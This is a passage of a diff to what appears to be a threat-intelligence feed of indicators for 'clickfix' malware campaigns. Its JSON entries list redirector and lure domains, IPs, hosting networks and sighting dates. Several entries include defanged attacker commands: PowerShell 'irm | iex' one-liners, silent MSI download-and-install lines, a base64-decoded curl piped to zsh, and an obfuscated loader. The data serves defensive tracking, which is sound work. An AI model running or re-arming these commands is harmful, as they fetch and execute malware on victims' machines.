     "browse-gh-codes.beer",
     "cloflare-codes.beer",
+    "browser.older-codes.beer",
     "img-codes-cloude.info"
    ]
   },
@@ -299476,6 +301628,64 @@
    ],
    "connects_to": [],
    "lure_from": []
+  },
+  {
+   "indicator": "thothicong.vn",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://thothicong.vn/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "103.97.127.158",
+   "asn": "AS56153",
+   "org": "LUUTRUSO-AS-VN - Digital Storage Company Limited, VN",
+   "country": "VN",
+   "ips": [
+    {
+     "ip": "103.97.127.158",
+     "asn": "AS56153",
+     "org": "LUUTRUSO-AS-VN - Digital Storage Company Limited, VN",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "thothicong.vn",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "(irm 'hxxps[:]//cosmical2049[.]com/lom3/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})|iex",
+    "iex(irm 'hxxps[:]//copiose[.]org/lom/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})",
+    "curl -s $(echo \"[encoded]\" | base64 -d) | zsh"
+   ],
+   "connects_to": [
+    "cosmical2049.com",
+    "copiose.org",
+    "escapeai.live"
+   ],
+   "lure_from": [
+    "sjkol.cc",
+    "mon-blanc-02.cfd",
+    "thu-ipad-03.cfd",
+    "interseq.at",
+    "abcsgftr.cc"
+   ]
   },
   {
    "indicator": "throttletechnologies.net",
@@ -301825,11 +304035,12 @@
    "actor_link": null,
    "commands": [
     "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"hxxps[:]//stratuopro[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"hxxps[:]//stratuta[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "powershell \"for(){$tngj={&($($dwjj='';(0x69, 0x65, 0x78)|%{$dwjj=$dwjj+[char]$_};$dwjj)) $($u='hxxps[:]//' + 'apyo[.]org/D0mo'; & {&($($fnin='';(0x69, 0x72, 0x6d)|%{$fnin=$fnin+[char]$_};$fnin)) $u})}; $x={& $tngj}; & $x;break}\""
+    "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"hxxps[:]//3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"hxxps[:]//stratuta[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
    ],
    "connects_to": [
     "stratuopro.com",
+    "3trues.com",
     "stratuta.com",
     "apyo.org"
    ],
@@ -301839,7 +304050,9 @@
     "tthcsslread21.cc",
     "tlschssl22read.cc",
     "ttccssl20co.cc",
-    "ttctsslre20.cc"
+    "ttctsslre20.cc",
+    "ddnchecf36.cc",
+    "ddnchecf33.cc"
    ]
   },
   {
@@ -302719,7 +304932,9 @@
     "browse-gh-codes.beer",
     "codes-veri.beer"
    ],
-   "lure_from": []
+   "lure_from": [
+    "browser.older-codes.beer"
+   ]
   },
   {
    "indicator": "topsugarsites.com",
@@ -311051,7 +313266,9 @@
     "browse-gh-codes.beer",
     "codes-veri.beer"
    ],
-   "lure_from": []
+   "lure_from": [
+    "browser.older-codes.beer"
+   ]
   },
   {
    "indicator": "undusport.com",
@@ -311472,6 +313689,65 @@
    ],
    "connects_to": [],
    "lure_from": []
+  },
+  {
+   "indicator": "unipark.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://help.unipark.com/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "141.193.213.11",
+   "asn": "AS209242",
+   "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
+   "country": "US",
+   "ips": [
+    {
+     "ip": "141.193.213.11",
+     "asn": "AS209242",
+     "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    },
+    {
+     "ip": "141.193.213.10",
+     "asn": "AS209242",
+     "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "help.unipark.com",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "irm 'hxxps[:]//prediyama[.]icu/[id]=[id]' | iex",
+    "(irm 'hxxp[:]//hagosuro[.]lc/dantestraff18/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'})|iex"
+   ],
+   "connects_to": [
+    "prediyama.icu",
+    "hagosuro.lc"
+   ],
+   "lure_from": [
+    "interseq.at"
+   ]
   },
   {
    "indicator": "uniqedecor.com",
@@ -321064,7 +323340,9 @@
     "browse-gh-codes.beer",
     "codes-veri.beer"
    ],
-   "lure_from": []
+   "lure_from": [
+    "browser.older-codes.beer"
+   ]
   },
   {
    "indicator": "vsm-security.de",
@@ -324665,7 +326943,9 @@
     "browse-gh-codes.beer",
     "codes-veri.beer"
    ],
-   "lure_from": []
+   "lure_from": [
+    "browser.older-codes.beer"
+   ]
   },
   {
    "indicator": "westernherbalmedicine.co.uk",
